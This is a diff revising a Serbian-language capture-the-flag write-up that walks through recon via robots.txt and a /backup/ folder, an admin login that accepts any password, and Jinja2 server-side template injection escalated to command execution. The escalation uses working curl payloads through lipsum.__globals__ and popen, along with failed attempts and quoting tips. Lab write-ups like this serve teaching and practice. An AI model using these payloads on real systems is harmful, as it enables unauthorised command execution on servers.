@@ -32,8 +32,6 @@ Detaljnije (`-sC -sV -p80`):
 |_/admin /backup/
 ```
 
-`robots.txt` je zlato za izviđanje — administratori tu često "sakriju" putanje koje ne žele da pauci indeksiraju, a time ih nama otkriju.
-
 ### /backup/ (nelinkovani folder)
 
 ```text
@@ -55,7 +53,7 @@ TODO pred produkciju (Nikola):
 verifikacioni token ovog build servera: WSK{...}   # flag izostavljen
 ```
 
-Beleška daje i **flag (BN2B)** i tri zlatna hinta za dalje:
+Beleška daje i **flag (BN2B)** i tri hinta za dalje:
 1. admin nalog prima bilo koju lozinku,
 2. "pregled release notes" je **Jinja2 SSTI**,
 3. `/backup/` je greška (što smo upravo iskoristili).
@@ -80,18 +78,43 @@ Privremeni nalog prima bilo šta (kao što beleška kaže), i dobijamo kolačić
 
 ### SSTI u "pregledu"
 
-`/admin/notes` ima formu koja POST-uje na `/admin/notes/preview` (polje `notes`). Potvrda ranjivosti:
+`/admin/notes` ima formu koja POST-uje na `/admin/notes/preview` (polje `notes`).
+
+prvo sam probao samo da otvorim preview, ali dobio 404:
+
+```text
+$ curl -i -b 'auth=1' build/admin/notes/preview
+HTTP/1.0 404 Not Found
+```
+
+skontao sam da mora **POST** zahtev. a imam i hint iz beleške da renderuje Jinja2, pa probam klasičan test za SSTI:
 
 ```text
 $ curl -i -b 'auth=1' -X POST build/admin/notes/preview -d 'notes={{7*7}}'
 ...<h2>Pregled</h2><div>49</div>
 ```
 
-`49` → **SSTI potvrđen** (Jinja2 izvršava izraz).
+izašlo `49` → znači izraz se stvarno izvršava, imamo **SSTI**. sad treba to da skaliram u nešto opasnije.
 
 ### Od SSTI do RCE
 
-Jinja2 u svaki šablon ubacuje global **`lipsum`** (funkcija → ima `__globals__`). Preko njega se dolazi do `os` modula i izvršavanja komandi:
+Jinja2 je Python, pa tražim put do nečeg jačeg. `lipsum` je ugrađeni global (funkcija → ima `__globals__`), pa preko njega mogu do `os` modula i komandi. ali nije išlo iz prve...
+
+**pokušaj 1** — sa `['os']`: greška, jer je `os` ostao bez navodnika (shell mi ih je pojeo), pa ga Jinja vidi kao praznu promenljivu:
+
+```text
+$ ... -d "notes={{ lipsum.__globals__['os'].popen('id').read() }}"
+[greska u obradi sablona: dict object has no element Undefined]
+```
+
+**pokušaj 2** — pređem na tačku `.os` (tu ne trebaju navodnici), ali spoljne navodnike ostavim jednostruke → opet greška, sad je `'id'` ostao bez navodnika:
+
+```text
+$ ... -d '...popen('id')...'
+[greska u obradi sablona: invalid cmd type (... Undefined, expected string)]
+```
+
+**pokušaj 3** — tek kad sam spoljne navodnike stavio **dvostruke** (`-d "..."`), a `'id'` unutra ostavio jednostruke, proradilo je:
 
 ```text
 $ curl -i -b 'auth=1' -X POST build/admin/notes/preview \
@@ -99,9 +122,7 @@ $ curl -i -b 'auth=1' -X POST build/admin/notes/preview \
 ...<div>uid=1000(build) gid=1000(build) groups=1000(build)</div>
 ```
 
-> **Lekcija o navodnicima** (koštala me nekoliko pokušaja):
-> - koristi `.os` (tačka) umesto `['os']` → nema potrebe za navodnicima oko ključa
-> - spoljni navodnici za `-d` moraju biti **dvostruki** `"..."`, a `'id'` unutra **jednostruki**; obrnuto se sudaraju i argument se izgubi (`expected string` / `Undefined`)
+pouka iz ovoga: `os` uzimaj preko tačke `.os` (bez navodnika), a za navodnike — spolja **dvostruki** `"..."`, unutra **jednostruki** `'...'`. obrnuto se sudare i argument se izgubi.
 
 ### User flag
 
